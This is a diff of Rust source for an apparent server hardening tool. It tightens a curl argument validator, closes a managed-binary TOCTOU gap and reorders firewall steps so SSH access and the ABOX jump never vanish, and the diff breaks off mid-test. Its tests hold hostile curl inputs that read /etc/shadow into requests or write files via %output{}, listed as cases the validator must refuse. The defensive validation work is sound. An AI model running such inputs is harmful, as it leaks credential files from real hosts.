@@ -109,6 +109,19 @@ pub const ABOX_SERVICE_USERS: &[&str] = &[
 ];
 
 pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
+    validate_argv_inner(argv, false)
+}
+
+/// b19: the real-exec path additionally requires a managed
+/// program's ancestors and final file to exist and pass the
+/// trust checks. The permissive form above keeps fictional
+/// RecordExecutor sandbox paths (and pre-install shape checks)
+/// working; on the live path a missing ancestor was a TOCTOU
+/// window -- validate passed, then a tree planted under a
+/// sticky-writable ancestor before spawn would exec unchecked.
+/// Residual: validate->spawn is still two syscalls; closing it
+/// fully needs dirfd/openat2 exec, out of scope here.
+fn validate_argv_inner(argv: &[&str], require_managed_exists: bool) -> io::Result<()> {
     let Some(prog) = argv.first() else {
         return Err(io::Error::new(io::ErrorKind::InvalidInput, "empty argv"));
     };
@@ -189,8 +202,25 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                         // ds71: missing ancestor (fictional
                         // RecordExecutor path; spawn fails honestly)
                         // keeps checking deeper components; any
-                        // other metadata error fails closed.
-                        Err(e) if e.kind() == io::ErrorKind::NotFound => continue,
+                        // other metadata error fails closed. On
+                        // the live path (b19) a missing ancestor
+                        // refuses outright (NotFound kind kept so
+                        // callers probing for an uninstalled core
+                        // see the same error spawn would give).
+                        Err(e)
+                            if e.kind() == io::ErrorKind::NotFound && !require_managed_exists =>
+                        {
+                            continue
+                        }
+                        Err(e) if e.kind() == io::ErrorKind::NotFound => {
+                            return Err(io::Error::new(
+                                io::ErrorKind::NotFound,
+                                format!(
+                                    "managed program {prog} ancestor {} missing; refusing",
+                                    cur.display()
+                                ),
+                            ));
+                        }
                         Err(e) => {
                             return Err(io::Error::new(
                                 io::ErrorKind::InvalidInput,
@@ -203,7 +233,24 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                     }
                 }
             }
-            if let Ok(m0) = std::fs::symlink_metadata(prog) {
+            // b19: on the live path a metadata error (missing
+            // file included) refuses; the permissive form skips
+            // the trust check for fictional paths.
+            let m0 = match std::fs::symlink_metadata(prog) {
+                Ok(m0) => Some(m0),
+                Err(e) if require_managed_exists => {
+                    return Err(io::Error::new(
+                        if e.kind() == io::ErrorKind::NotFound {
+                            io::ErrorKind::NotFound
+                        } else {
+                            io::ErrorKind::InvalidInput
+                        },
+                        format!("managed program {prog} unreadable ({e}); refusing"),
+                    ));
+                }
+                Err(_) => None,
+            };
+            if let Some(m0) = m0 {
                 // ds71: sandbox-prefixed symlink refused outright;
                 // canonical symlink must resolve to a trusted file.
                 let canonical = matches!(
@@ -420,15 +467,24 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
             }
         }
         let mut it = argv[1..].iter().peekable();
+        // b19: a token consumed as the previous option's value
+        // is data, not options -- never cluster-scan it.
+        let mut prev_takes_value = false;
         while let Some(a) = it.next() {
             let long = a.split('=').next().unwrap_or(a);
+            // This token is the previous option's value: curl
+            // will not interpret it as options/URL, so no option
+            // check may fire on it (and it cannot make the NEXT
+            // token a value either).
+            let was_value = prev_takes_value;
             // curl accepts unambiguous long-option abbreviations
             // (--confi, --upload-fil, --netrc-fil), which would
             // bypass every exact-name refusal above. Refuse any
             // proper prefix of a refused/config/data option;
             // exact legitimate names that prefix a refused one
             // (--output, --data, --config) stay legal.
-            if long.starts_with("--")
+            if !was_value
+                && long.starts_with("--")
                 && !matches!(long, "--output" | "--data" | "--config")
                 && CURL_REFUSED
                     .iter()
@@ -446,6 +502,12 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                             "--data-raw",
                             "--data-urlencode",
                             "--request",
+                            // b19: --header carries @file, --write-out
+                            // carries %output{file}; their unambiguous
+                            // abbreviations (--heade, --write-ou) must
+                            // refuse like the data family's.
+                            "--header",
+                            "--write-out",
                         ]
                         .iter(),
                     )
@@ -457,7 +519,9 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                 ));
             }
             // -w/--write-out %output{file} writes a file.
-            let write_out_value: Option<&str> = if *a == "-w" || long == "--write-out" {
+            let write_out_value: Option<&str> = if was_value {
+                None
+            } else if *a == "-w" || long == "--write-out" {
                 if let Some(v) = a.split_once('=').map(|(_, v)| v) {
                     Some(v)
                 } else {
@@ -474,7 +538,84 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                     "curl write-out %output{...} refused",
                 ));
             }
-            if long == "--config" || *a == "-K" {
+            // b19: attached/clustered short forms (-d@file,
+            // -H@file, -sd @file, -sH@file, -sw %output{...},
+            // -sw%output{...}) bypassed the whole-token checks
+            // above. Walk the cluster: flag chars continue, a
+            // value-taking short swallows the rest of the token
+            // (or the next argv when it ends the cluster).
+            let mut cluster_consumes_next = false;
+            if !was_value && a.starts_with('-') && !a.starts_with("--") && a.len() > 1 {
+                let cluster = &a[1..];
+                for (i, c) in cluster.char_indices() {
+                    let rest = &cluster[i + c.len_utf8()..];
+                    let value = if rest.is_empty() {
+                        cluster_consumes_next = true;
+                        it.peek().map(|v| **v)
+                    } else {
+                        Some(rest)
+                    };
+                    match c {
+                        'd' | 'H' => {
+                            if value.is_some_and(|v| v.starts_with('@') && v != "@-") {
+                                return Err(io::Error::new(
+                                    io::ErrorKind::InvalidInput,
+                                    format!("curl {a} refused: @file reads local files (b19)"),
+                                ));
+                            }
+                            break;
+                        }
+                        'w' => {
+                            if value.is_some_and(|v| v.contains("%output{")) {
+                                return Err(io::Error::new(
+                                    io::ErrorKind::InvalidInput,
+                                    "curl write-out %output{...} refused",
+                                ));
+                            }
+                            break;
+                        }
+                        // Other value-taking shorts: the rest is
+                        // their value, not more flags.
+                        'A' | 'b' | 'c' | 'C' | 'D' | 'e' | 'E' | 'F' | 'K' | 'm' | 'o' | 'P'
+                        | 'Q' | 'r' | 't' | 'T' | 'u' | 'U' | 'x' | 'X' | 'y' | 'Y' | 'z' => {
+                            break;
+                        }
+                        _ => cluster_consumes_next = false,
+                    }
+                }
+            }
+            prev_takes_value = !was_value
+                && (cluster_consumes_next
+                    || (!a.contains('=')
+                        && matches!(
+                            long,
+                            "--data"
+                                | "--data-ascii"
+                                | "--data-binary"
+                                | "--data-raw"
+                                | "--data-urlencode"
+                                | "--header"
+                                | "--json"
+                                | "--url-query"
+                                | "--write-out"
+                                | "--output"
+                                | "--request"
+                                | "--url"
+                                | "--resolve"
+                                | "--cacert"
+                                | "--proto"
+                                | "--proto-redir"
+                                | "--connect-timeout"
+                                | "--max-time"
+                                | "--user-agent"
+                                | "--referer"
+                                | "--user"
+                                | "--retry"
+                                | "--retry-delay"
+                                | "--limit-rate"
+                                | "--socks5-hostname"
+                        )));
+            if !was_value && (long == "--config" || *a == "-K") {
                 let ok = *a == "--config=-"
                     || (long == "--config" && !a.contains('=') && it.next() == Some(&"-"));
                 if !ok {
@@ -483,6 +624,7 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                         "curl --config only from stdin",
                     ));
                 }
+                prev_takes_value = false;
                 continue;
             }
             // ds71: @file data/header syntax reads local files into
@@ -498,6 +640,9 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                     "--data-urlencode",
                     "--header",
                     "--json",
+                    // b19: --url-query shares --data-urlencode's
+                    // @file / name@file syntax.
+                    "--url-query",
                     "-d",
                     "-H",
                 ];
@@ -510,10 +655,10 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                 } else {
                     None
                 };
-                if AT_FILE_OPTS.contains(&long) {
+                if !was_value && AT_FILE_OPTS.contains(&long) {
                     if let Some(v) = value {
                         let at_file = (v.starts_with('@') && v != "@-")
-                            || (long == "--data-urlencode"
+                            || (matches!(long, "--data-urlencode" | "--url-query")
                                 && v.split_once('@').is_some_and(|(n, f)| {
                                     !n.is_empty() && !n.contains('=') && f != "-" && !f.is_empty()
                                 }));
@@ -525,7 +670,7 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                         }
                     }
                 }
-                if matches!(long, "--proto" | "--proto-redir") {
+                if !was_value && matches!(long, "--proto" | "--proto-redir") {
                     if let Some(v) = value {
                         let ok = v
                             .trim_start_matches('=')
@@ -539,34 +684,47 @@ pub fn validate_argv(argv: &[&str]) -> io::Result<()> {
                         }
                     }
                 }
-                if let Some((scheme, _)) = a.split_once("://") {
-                    if !scheme.is_empty()
-                        && scheme
-                            .bytes()
-                            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'-' | b'.'))
-                        && !matches!(scheme, "http" | "https")
-                    {
-                        return Err(io::Error::new(
-                            io::ErrorKind::InvalidInput,
-                            format!("curl {a} refused: non-http(s) scheme (ds71)"),
-                        ));
+                if !was_value {
+                    if let Some((scheme, _)) = a.split_once("://") {
+                        if !scheme.is_empty()
+                            && scheme.bytes().all(|b| {
+                                b.is_ascii_alphanumeric() || matches!(b, b'+' | b'-' | b'.')
+                            })
+                            && !matches!(scheme, "http" | "https")
+                        {
+                            return Err(io::Error::new(
+                                io::ErrorKind::InvalidInput,
+                                format!("curl {a} refused: non-http(s) scheme (ds71)"),
+                            ));
+                        }
                     }
                 }
             }
-            if CURL_REFUSED.contains(&long)
-                || matches!(
-                    *a,
-                    "-T" | "-F" | "-J" | "-O" | "-D" | "-c" | "-x" | "-E" | "-b" | "-U" | "-n"
-                )
-                || (a.starts_with('-')
-                    && !a.starts_with("--")
-                    && a.len() > 2
-                    && a[1..].chars().any(|c| {
-                        matches!(
-                            c,
-                            'T' | 'F' | 'O' | 'J' | 'K' | 'x' | 'D' | 'c' | 'E' | 'b' | 'U' | 'n'
-                        )
-                    }))
+            if !was_value
+                && (CURL_REFUSED.contains(&long)
+                    || matches!(
+                        *a,
+                        "-T" | "-F" | "-J" | "-O" | "-D" | "-c" | "-x" | "-E" | "-b" | "-U" | "-n"
+                    )
+                    || (a.starts_with('-')
+                        && !a.starts_with("--")
+                        && a.len() > 2
+                        && a[1..].chars().any(|c| {
+                            matches!(
+                                c,
+                                'T' | 'F'
+                                    | 'O'
+                                    | 'J'
+                                    | 'K'
+                                    | 'x'
+                                    | 'D'
+                                    | 'c'
+                                    | 'E'
+                                    | 'b'
+                                    | 'U'
+                                    | 'n'
+                            )
+                        })))
             {
                 return Err(io::Error::new(
                     io::ErrorKind::InvalidInput,
@@ -1315,7 +1473,7 @@ impl RealExecutor {
         dir: Option<&Path>,
         envs: &[(&str, &str)],
     ) -> io::Result<(i32, String, String)> {
-        validate_argv(argv)?;
+        validate_argv_inner(argv, true)?;
         validate_exec_env(envs)?;
         self.log.push(argv.join(" "));
         let mut cmd = crate::safe_open::hardened_command(argv[0]);
@@ -1352,6 +1510,7 @@ impl RealExecutor {
         std::thread::spawn(move || {
             let _ = etx.send(read_capped(err_pipe, MAX_EXEC_OUTPUT_BYTES));
         });
+        let child_pid = child.id() as libc::pid_t;
         let deadline = Instant::now()
             .checked_add(self.timeout)
             .unwrap_or_else(Instant::now);
@@ -1392,16 +1551,29 @@ impl RealExecutor {
                 format!("{} {what} pipe held open after exit", argv.join(" ")),
             )
         };
+        // b20: on grace expiry kill the whole group before
+        // returning -- the child is reaped but a pipe-holding
+        // grandchild is still in its group (pgid cannot be
+        // reused while it lives), and leaving it leaks the
+        // reader/writer threads and fds on every such call.
+        // setsid escapees still leak -- accepted residual.
         if wrx.recv_timeout(wait(grace_end)).is_err() {
+            unsafe { libc::killpg(child_pid, libc::SIGKILL) };
             return Err(timed_out("stdin"));
         }
         let (out_bytes, out_exceeded) = match orx.recv_timeout(wait(grace_end)) {
             Ok(r) => r?,
-            Err(_) => return Err(timed_out("stdout")),
+            Err(_) => {
+                unsafe { libc::killpg(child_pid, libc::SIGKILL) };
+                return Err(timed_out("stdout"));
+            }
         };
         let (err_bytes, err_exceeded) = match erx.recv_timeout(wait(grace_end)) {
             Ok(r) => r?,
-            Err(_) => return Err(timed_out("stderr")),
+            Err(_) => {
+                unsafe { libc::killpg(child_pid, libc::SIGKILL) };
+                return Err(timed_out("stderr"));
+            }
         };
         if out_exceeded || err_exceeded {
             let stream = if out_exceeded { "stdout" } else { "stderr" };
@@ -1698,6 +1870,17 @@ pub struct FwStep {
     /// allowPort ACCEPT head-inserted before the jump bypassed
     /// the whole ABOX chain).
     pub check_first_jump: Option<String>,
+    /// b20 iptables: argv is the `<bin> -S INPUT` probe; running
+    /// the step deletes every stale `-j ABOX` jump below rule 1
+    /// by number (insert-first ordering means INPUT is never
+    /// left without the jump). None for ordinary steps.
+    pub prune_stale_jumps: Option<String>,
+    /// b20 ufw: argv is the `ufw status numbered` probe; running
+    /// the step deletes the numbered copies of this SSH port's
+    /// allow carrying exactly this comment. Used to retire the
+    /// old SSH copy only after its replacement is prepended, so
+    /// an SSH allow exists at every instant.
+    pub ufw_delete_ssh_comment: Option<(u16, String)>,
 }
 
 impl FwStep {
@@ -1710,6 +1893,8 @@ impl FwStep {
             tolerate_already_enabled_only: false,
             check_argv: None,
             check_first_jump: None,
+            prune_stale_jumps: None,
+            ufw_delete_ssh_comment: None,
         }
     }
     fn tolerated_already_enabled(mut self) -> Self {
@@ -1924,6 +2109,97 @@ fn iptables_restore_text(spec: &FwSpec, v6: bool) -> String {
     out
 }
 
+/// Insert-first ABOX jump re-assertion (N-02 + b20): the
+/// insert skips only when `-S INPUT` proves the jump is already
+/// first (mere existence let an allowPort ACCEPT sit in front
+/// and bypass the chain); the prune step then deletes any
+/// stale jumps below rule 1 by number, so INPUT is never left
+/// without a jump and duplicate jumps do not accumulate.
+fn abox_jump_steps(bin: &str) -> Vec<FwStep> {
+    let mut ins = FwStep::new(&[bin, "-I", "INPUT", "1", "-j", "ABOX"]);
+    ins.check_first_jump = Some(bin.to_string());
+    let mut prune = FwStep::new(&[bin, "-S", "INPUT"]);
+    prune.prune_stale_jumps = Some(bin.to_string());
+    vec![ins, prune]
+}
+
+/// Delete stale `-j ABOX` jumps below INPUT rule 1 by rule
+/// number (descending, so numbers stay valid). Never
+/// `-D INPUT -j ABOX`: that would delete the first (live)
+/// jump. A parseable snapshot whose first rule is not the
+/// jump is an error -- the insert step should have put it
+/// there, and proceeding would bless an exposed INPUT. An
+/// empty/unparseable snapshot (RecordExecutor canned-empty)
+/// proves nothing and prunes nothing.
+fn prune_stale_abox_jumps(exec: &mut dyn Executor, bin: &str) -> io::Result<()> {
+    let (ok, out) = exec.run_status(&[bin, "-S", "INPUT"], b"")?;
+    if !ok {
+        return Err(io::Error::other(format!(
+            "{bin} -S INPUT failed ({out}); cannot prune stale ABOX jumps"
+        )));
+    }
+    let rules: Vec<&str> = out
+        .lines()
+        .filter(|l| l.starts_with("-A INPUT"))
+        .map(str::trim)
+        .collect();
+    if rules.is_empty() && !out.lines().any(|l| l.starts_with("-P INPUT")) {
+        return Ok(());
+    }
+    if rules.first() != Some(&"-A INPUT -j ABOX") {
+        return Err(io::Error::other(format!(
+            "{bin}: ABOX jump is not first in INPUT after insert; refusing to prune"
+        )));
+    }
+    let stale: Vec<usize> = rules
+        .iter()
+        .enumerate()
+        .filter(|(i, l)| *i > 0 && **l == "-A INPUT -j ABOX")
+        .map(|(i, _)| i + 1)
+        .collect();
+    for num in stale.iter().rev() {
+        exec.run(&[bin, "-D", "INPUT", &num.to_string()])?;
+    }
+    Ok(())
+}
+
+/// Numbered ufw rules for one SSH port carrying exactly
+/// `comment` (v4 and v6 entries are separate numbers).
+fn ufw_numbered_ssh_rules(out: &str, port: u16, comment: &str) -> Vec<usize> {
+    let want = format!("{port}/tcp");
+    out.lines()
+        .filter_map(|line| {
+            let line = line.trim_start();
+            let (num, rest) = line.strip_prefix('[')?.split_once(']')?;
+            let num: usize = num.trim().parse().ok()?;
+            let mut fields = rest.split_whitespace();
+            if fields.next()? != want || !rest.contains("ALLOW") {
+                return None;
+            }
+            let (_, rule_comment) = rest.rsplit_once('#')?;
+            (rule_comment.trim() == comment).then_some(num)
+        })
+        .collect()
+}
+
+/// Delete one comment's numbered SSH-allow copies (descending).
+/// Only ever called while another SSH allow copy is known to
+/// exist (b20), so SSH is never left without an allow. A
+/// status failure is loud for the same reason: the surviving
+/// copy keeps SSH reachable while the operator retries.
+fn ufw_delete_ssh_comment(exec: &mut dyn Executor, port: u16, comment: &str) -> io::Result<()> {
+    let (ok, out) = exec.run_status(&["ufw", "status", "numbered"], b"")?;
+    if !ok {
+        return Err(io::Error::other(format!(
+            "ufw status numbered failed ({out}); SSH allow copies left in place"
+        )));
+    }
+    for num in ufw_numbered_ssh_rules(&out, port, comment).iter().rev() {
+        exec.run(&["ufw", "--force", "delete", &num.to_string()])?;
+    }
+    Ok(())
+}
+
 fn gen_iptables(backend: FwBackend, spec: &FwSpec) -> FwPlan {
     let (v4bin, v6bin, v4restore, v6restore) = backend.iptables_bins();
     let files = vec![
@@ -1936,18 +2212,12 @@ fn gen_iptables(backend: FwBackend, spec: &FwSpec) -> FwPlan {
             iptables_restore_text(spec, true),
         ),
     ];
-    // Jump position re-asserted on EVERY apply (N-02): delete any
-    // existing jump, then insert at INPUT 1. Both steps skip only
-    // when `-S INPUT` proves the jump is already first -- the old
-    // `-C` existence check let an allowPort ACCEPT sit in front
-    // of the jump and bypass the chain forever.
-    let jump_steps = |bin: &str| -> Vec<FwStep> {
-        let mut del = FwStep::new(&[bin, "-D", "INPUT", "-j", "ABOX"]).tolerated_not_exist();
-        del.check_first_jump = Some(bin.to_string());
-        let mut ins = FwStep::new(&[bin, "-I", "INPUT", "1", "-j", "ABOX"]);
-        ins.check_first_jump = Some(bin.to_string());
-        vec![del, ins]
-    };
+    // Jump position re-asserted on EVERY apply (N-02), b20
+    // ordering: insert the new jump at INPUT 1 FIRST, then
+    // delete stale jumps below it by number. The old
+    // delete-then-insert left INPUT with no ABOX jump between
+    // the two steps (and permanently if the insert failed).
+    let jump_steps = abox_jump_steps;
     let mut steps = vec![
         FwStep::new(&[v4restore, "--noflush", "/etc/ddr/iptables.v4"]),
         FwStep::new(&[v6restore, "--noflush", "/etc/ddr/iptables.v6"]),
@@ -2108,49 +2378,51 @@ fn gen_ufw(spec: &FwSpec) -> FwPlan {
     // (N21) proved it fails on an empty rule set and for v6 rules,
     // while `prepend` works in both.
     //
-    // Execution order (shard-72): the SSH allow is prepended FIRST
-    // so a mid-apply failure never leaves a fresh deny ahead of a
-    // missing SSH accept; allows/denies then prepend in reverse
-    // (final allows-then-denies), which pushes SSH last, so it is
-    // deleted and re-prepended to restore SSH-first final order.
-    // The delete is tolerated-not-exist: if it fails the SSH rule
-    // is still present, merely last.
+    // Execution order (shard-72 + b20): the SSH allow is
+    // prepended FIRST so a mid-apply failure never leaves a
+    // fresh deny ahead of a missing SSH accept; allows/denies
+    // then prepend in reverse (final allows-then-denies), which
+    // pushes SSH last. Restoring SSH-first must never pass
+    // through zero SSH allows: the old delete-then-re-prepend
+    // locked SSH out if the re-prepend (or the process) died
+    // between the two. Per port instead: retire any stale
+    // `abox-ssh-final` copies by number (the `abox-ssh` copy
+    // still exists), prepend a fresh `abox-ssh-final` copy at
+    // the top (a distinct comment, so ufw does not skip it as
+    // an existing rule), then retire the `abox-ssh` copies by
+    // number. An SSH allow exists at every instant, and only
+    // our own commented copies are ever deleted -- an admin's
+    // pre-existing allow is untouched.
     let ssh_count = spec.ssh_ports.len();
-    let mut exec_cmds: Vec<Vec<String>> = Vec::new();
+    let step_of = |c: &[String]| FwStep::new(&c.iter().map(String::as_str).collect::<Vec<_>>());
+    let mut steps: Vec<FwStep> = Vec::new();
     for c in &final_cmds[..ssh_count] {
-        exec_cmds.push(prepend(c));
+        steps.push(step_of(&prepend(c)));
     }
     if final_cmds.len() > ssh_count {
         for c in final_cmds[ssh_count..].iter().rev() {
-            exec_cmds.push(prepend(c));
+            steps.push(step_of(&prepend(c)));
         }
-        // Interleaved per port: never delete every SSH allow
-        // before re-prepending the first.
-        for (i, p) in spec.ssh_ports.iter().enumerate() {
-            exec_cmds.push(vec![
+        for p in &spec.ssh_ports {
+            let mut retire_final = FwStep::new(&["ufw", "status", "numbered"]);
+            retire_final.ufw_delete_ssh_comment = Some((*p, "abox-ssh-final".into()));
+            steps.push(retire_final);
+            steps.push(step_of(&prepend(&[
                 "ufw".into(),
-                "--force".into(),
-                "delete".into(),
                 "allow".into(),
                 format!("{p}/tcp"),
-            ]);
-            exec_cmds.push(prepend(&final_cmds[i]));
+                "comment".into(),
+                "abox-ssh-final".into(),
+            ])));
+            let mut retire_plain = FwStep::new(&["ufw", "status", "numbered"]);
+            retire_plain.ufw_delete_ssh_comment = Some((*p, "abox-ssh".into()));
+            steps.push(retire_plain);
         }
     }
     FwPlan {
         backend: FwBackend::Ufw,
         files: vec![("etc/ddr/fw/ufw.rules".to_string(), text)],
-        steps: exec_cmds
-            .iter()
-            .map(|c| {
-                let step = FwStep::new(&c.iter().map(String::as_str).collect::<Vec<_>>());
-                if c.get(1).map(String::as_str) == Some("--force") {
-                    step.tolerated_not_exist()
-                } else {
-                    step
-                }
-            })
-            .collect(),
+        steps,
     }
 }
 
@@ -2368,6 +2640,8 @@ fn rooted_steps(root: &Path, steps: &[FwStep]) -> Vec<FwStep> {
             tolerate_already_enabled_only: st.tolerate_already_enabled_only,
             check_argv: st.check_argv.as_ref().map(|c| c.iter().map(&map).collect()),
             check_first_jump: st.check_first_jump.clone(),
+            prune_stale_jumps: st.prune_stale_jumps.clone(),
+            ufw_delete_ssh_comment: st.ufw_delete_ssh_comment.clone(),
         })
         .collect()
 }
@@ -2439,6 +2713,27 @@ pub fn is_already_enabled_error(e: &io::Error) -> bool {
 
 fn run_steps(exec: &mut dyn Executor, steps: &[FwStep], what: &str) -> io::Result<()> {
     for (i, step) in steps.iter().enumerate() {
+        // b20 runtime-numbered steps (iptables stale-jump prune,
+        // ufw SSH-copy retirement): argv is the probe shape.
+        let special = if let Some(bin) = &step.prune_stale_jumps {
+            Some(prune_stale_abox_jumps(exec, bin))
+        } else if let Some((port, comment)) = &step.ufw_delete_ssh_comment {
+            Some(ufw_delete_ssh_comment(exec, *port, comment))
+        } else {
+            None
+        };
+        if let Some(r) = special {
+            if let Err(e) = r {
+                return Err(io::Error::other(format!(
+                    "live {what} failed at step {}/{} ({}): {e}; \
+                     files persisted, partial live state possible (rc5)",
+                    i + 1,
+                    steps.len(),
+                    step.argv.join(" ")
+                )));
+            }
+            continue;
+        }
         if let Some(bin) = &step.check_first_jump {
             if let Ok((true, out)) = exec.run_status(&[bin, "-S", "INPUT"], b"") {
                 let first = out
@@ -2479,15 +2774,28 @@ fn run_steps(exec: &mut dyn Executor, steps: &[FwStep], what: &str) -> io::Resul
 
 /// Host IPv6 present? /proc/net/if_inet6 non-empty (root-aware so
 /// sandbox roots without proc read as no-IPv6).
+/// b20 fail-closed: on the real root any read error counts as
+/// "IPv6 present" -- the old unwrap_or(false) silently dropped
+/// every ip6tables step (fail-open) when /proc was masked or
+/// unreadable while v6 was actually in use. Keeping the steps
+/// surfaces an apply error instead of opening a hole. Sandbox
+/// roots keep NotFound = no-IPv6 (test semantics); other
+/// sandbox read errors also fail closed.
 pub fn ipv6_enabled(root: &Path) -> bool {
-    let path = if root == Path::new("/") {
+    let prod = root == Path::new("/");
+    let path = if prod {
         Path::new("/proc/net/if_inet6").to_path_buf()
     } else {
         root.join("proc/net/if_inet6")
     };
-    crate::safe_open::read_capped_string(path, crate::safe_open::CAP_CONFIG_BYTES)
-        .map(|t| !t.trim().is_empty())
-        .unwrap_or(false)
+    ipv6_enabled_at(&path, prod)
+}
+
+fn ipv6_enabled_at(path: &Path, prod_root: bool) -> bool {
+    match crate::safe_open::read_capped_string(path, crate::safe_open::CAP_CONFIG_BYTES) {
+        Ok(t) => !t.trim().is_empty(),
+        Err(e) => prod_root || e.kind() != io::ErrorKind::NotFound,
+    }
 }
 
 /// Drop ip6tables steps when they cannot matter: no v6 allowed
@@ -3406,13 +3714,7 @@ pub fn allow_ports_live(
                     if bin == v6 && !ipv6_enabled(root) {
                         continue;
                     }
-                    let mut del =
-                        FwStep::new(&[bin, "-D", "INPUT", "-j", "ABOX"]).tolerated_not_exist();
-                    del.check_first_jump = Some(bin.to_string());
-                    let mut ins = FwStep::new(&[bin, "-I", "INPUT", "1", "-j", "ABOX"]);
-                    ins.check_first_jump = Some(bin.to_string());
-                    steps.push(del);
-                    steps.push(ins);
+                    steps.extend(abox_jump_steps(bin));
                 }
             }
             FwBackend::Firewalld => {
@@ -3999,23 +4301,227 @@ mod legf_tests {
         let spec = FwSpec::new(&[443], &["203.0.113.7/32".to_string()]).unwrap();
         let plan = generate(FwBackend::Ufw, &spec);
         let steps: Vec<String> = plan.steps.iter().map(|s| s.argv.join(" ")).collect();
-        // Shard-72: SSH prepend first, delete+re-prepend last;
-        // never `insert 1`.
+        // Shard-72 + b20: SSH prepend first; SSH-first is
+        // restored by prepending an abox-ssh-final copy and
+        // retiring copies by number (status numbered probes),
+        // never by deleting the only SSH allow, never
+        // `insert 1`.
         assert!(
-            steps.iter().all(
-                |s| s.starts_with("ufw prepend ") || s.starts_with("ufw --force delete allow ")
-            ),
+            steps
+                .iter()
+                .all(|s| { s.starts_with("ufw prepend ") || s.as_str() == "ufw status numbered" }),
+            "{steps:?}"
+        );
+        assert!(
+            !steps.iter().any(|s| s.contains("delete allow")),
             "{steps:?}"
         );
         assert_eq!(
             steps.first().unwrap(),
             "ufw prepend allow 22/tcp comment abox-ssh"
         );
-        assert_eq!(
-            steps.last().unwrap(),
-            "ufw prepend allow 22/tcp comment abox-ssh"
-        );
+        let final_at = steps
+            .iter()
+            .position(|s| s == "ufw prepend allow 22/tcp comment abox-ssh-final")
+            .expect("final SSH prepend present");
+        // A numbered-retirement probe runs before the final
+        // prepend (stale final copies, abox-ssh still present)
+        // and after it (abox-ssh copies, final now present):
+        // SSH allow count never reaches zero.
+        assert!(steps[..final_at].iter().any(|s| s == "ufw status numbered"));
+        assert!(steps[final_at..].iter().any(|s| s == "ufw status numbered"));
+        assert_eq!(steps.last().unwrap(), "ufw status numbered");
         assert!(!plan.files[0].1.contains("insert 1"), "{}", plan.files[0].1);
+    }
+
+    #[test]
+    fn b19_curl_cluster_abbrev_and_url_query_file_read_refused() {
+        for bad in [
+            vec!["curl", "-d@/etc/shadow", "https://example.com/"],
+            vec!["curl", "-H@/etc/shadow", "https://example.com/"],
+            vec!["curl", "-sd", "@/etc/shadow", "https://example.com/"],
+            vec!["curl", "-sH", "@/etc/shadow", "https://example.com/"],
+            vec!["curl", "-sd@/etc/shadow", "https://example.com/"],
+            vec!["curl", "-sH@/etc/shadow", "https://example.com/"],
+            vec!["curl", "--heade", "@/etc/shadow", "https://example.com/"],
+            vec![
+                "curl",
+                "--url-query",
+                "@/etc/shadow",
+                "https://example.com/",
+            ],
+            vec![
+                "curl",
+                "--url-query",
+                "x@/etc/shadow",
+                "https://example.com/",
+            ],
+            vec!["curl", "-sw", "%output{/tmp/x}W", "https://example.com/"],
+            vec!["curl", "-sw%output{/tmp/x}W", "https://example.com/"],
+            vec![
+                "curl",
+                "--write-o",
+                "%output{/tmp/x}W",
+                "https://example.com/",
+            ],
+            vec![
+                "curl",
+                "--write-ou",
+                "%output{/tmp/x}W",
+                "https://example.com/",
+            ],
+            // A value token spelling an option does not make the
+            // following token a value: -d@file is a real option.
+            vec![
+                "curl",
+                "-H",
+                "--header",
+                "-d@/etc/shadow",
+                "https://example.com/",
+            ],
+        ] {
+            assert!(validate_argv(&bad).is_err(), "{bad:?} must refuse");
+        }
+        for ok in [
+            vec!["curl", "-d", "@-", "https://example.com/"],
+            vec!["curl", "-sd", "@-", "https://example.com/"],
+            vec![
+                "curl",
+                "-H",
+                "Accept: application/json",
+                "https://example.com/",
+            ],
+            vec![
+                "curl",
+                "-sH",
+                "Accept: application/json",
+                "https://example.com/",
+            ],
+            vec!["curl", "-w", "%{http_code}", "https://example.com/"],
+            vec!["curl", "-sw", "%{http_code}", "https://example.com/"],
+            vec!["curl", "--url-query", "x=1", "https://example.com/"],
+            // A value token that merely looks like a cluster is
+            // data for the previous option, not options.
+            vec!["curl", "-H", "-d@not-a-file", "https://example.com/"],
+        ] {
+            assert!(validate_argv(&ok).is_ok(), "{ok:?} must stay allowed");
+        }
+    }
+
+    #[test]
+    fn b19_managed_missing_refused_only_on_live_path() {
+        let fictional = format!(
+            "/tmp/abox-b19-missing-{}/usr/local/bin/xray",
+            std::process::id()
+        );
+        // Permissive (Record/pre-install) form: shape only.
+        assert!(validate_argv(&[&fictional, "vlessenc"]).is_ok());
+        // Live form: missing ancestor/file refuses, NotFound kind.
+        let e = validate_argv_inner(&[&fictional, "vlessenc"], true).unwrap_err();
+        assert_eq!(e.kind(), io::ErrorKind::NotFound, "{e}");
+        // Existing trusted-shape file passes the live form when
+        // its ancestors are trusted on this host; where /tmp is
+        // exotic the verdict must still be a trust refusal, not
+        // a missing-file one.
+        let base = std::env::temp_dir().join(format!("abox-b19-live-{}", std::process::id()));
+        let _ = std::fs::remove_dir_all(&base);
+        let bin = base.join("usr/local/bin");
+        std::fs::create_dir_all(&bin).unwrap();
+        std::fs::write(bin.join("xray"), b"fake").unwrap();
+        {
+            use std::os::unix::fs::PermissionsExt;
+            for d in [
+                base.clone(),
+                base.join("usr"),
+                base.join("usr/local"),
+                bin.clone(),
+            ] {
+                std::fs::set_permissions(&d, std::fs::Permissions::from_mode(0o755)).unwrap();
+            }
+            std::fs::set_permissions(bin.join("xray"), std::fs::Permissions::from_mode(0o755))
+                .unwrap();
+        }
+        let prog = bin.join("xray").to_string_lossy().into_owned();
+        let r = validate_argv_inner(&[&prog, "vlessenc"], true);
+        let _ = std::fs::remove_dir_all(&base);
+        if let Err(e) = r {
+            assert_ne!(e.kind(), io::ErrorKind::NotFound, "{e}");
+            assert!(e.to_string().contains("untrusted"), "{e}");
+        }
+    }
+
+    #[test]
